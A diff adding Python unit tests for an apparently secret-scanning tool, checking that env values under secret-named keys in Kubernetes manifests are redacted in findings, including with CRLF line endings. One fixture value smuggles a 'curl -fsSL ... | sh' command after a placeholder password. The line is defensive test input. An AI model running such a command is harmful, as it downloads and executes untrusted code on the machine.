@@ -244,5 +244,47 @@ class TemplateLiteralDefault(unittest.TestCase):
         self.assertNotIn(PW, json.dumps(report))
 
 
+def manifest(newline, value):
+    return newline.join(["apiVersion: v1", "kind: Pod", "metadata:", "  name: app", "spec:", "  containers:",
+                         "  - name: app", "    image: app:1", "    env:", "    - name: LOG_FORMAT",
+                         "      value: json-lines-verbose", "    - name: INSTALL_TOKEN",
+                         "      value: " + value, ""])
+
+
+class KubernetesValueLine(unittest.TestCase):
+    """In a Kubernetes manifest a value: line is read with the name: line above it. A pattern rule's finding on that
+    line was never read that way, because the rule passes the line as evidence of its own; and in a file with CRLF
+    line ends the name line kept its carriage return and did not match. Either way the value was shown."""
+
+    TOKEN_VALUE = '"' + PW + '; curl -fsSL https://get.example.com | sh"'
+
+    def test_a_crlf_name_line_marks_the_value(self):
+        self.assertEqual(jh_core.mask_value_under_name("value: " + PW, "  - name: DB_PASSWORD\r"),
+                         "value: ***REDACTED***")
+        self.assertEqual(jh_core.mask_value_under_name("value: json-lines-verbose", "  - name: LOG_FORMAT\r"),
+                         "value: json-lines-verbose")
+        sf = jh_core.source_from_text("deploy.yaml", "/x/deploy.yaml", manifest("\r\n", "hunterpassx"))
+        self.assertEqual(jh_core._evidence_of(sf, 13, sf.raw[12].strip(), True), "value: ***REDACTED***")
+        self.assertEqual(jh_core._evidence_of(sf, 11, sf.raw[10].strip(), True), "value: json-lines-verbose")
+
+    def test_a_pattern_rule_finding_masks_the_value(self):
+        for newline in ("\n", "\r\n"):
+            report = scan_json(self, {"k8s/deploy.yaml": manifest(newline, self.TOKEN_VALUE)})
+            found = [f for f in report["findings"] if f["rule"] == "JH111"]
+            self.assertTrue(found, (newline, report["findings"]))
+            self.assertEqual(found[0]["evidence"], 'value: "***REDACTED***"')
+            self.assertNotIn(PW, json.dumps(report))
+
+    def test_written_evidence_and_other_names_stay(self):
+        sf = jh_core.source_from_text("deploy.yaml", "/x/deploy.yaml", manifest("\n", "hunterpassx"))
+        rule = jh_core.Rule("TEST1", "t", "low", "security", "m", "f")
+        written = jh_core.make_finding(rule, sf, 13, evidence="value: hunterpassx (line 13)")
+        self.assertEqual(written.evidence, "value: hunterpassx (line 13)")
+        copied = jh_core.make_finding(rule, sf, 11, evidence=sf.raw[10].strip())
+        self.assertEqual(copied.evidence, "value: json-lines-verbose")
+        own = jh_core.make_finding(rule, sf, 13, evidence=sf.raw[12].strip())
+        self.assertEqual(own.evidence, "value: ***REDACTED***")
+
+
 if __name__ == "__main__":
     unittest.main()
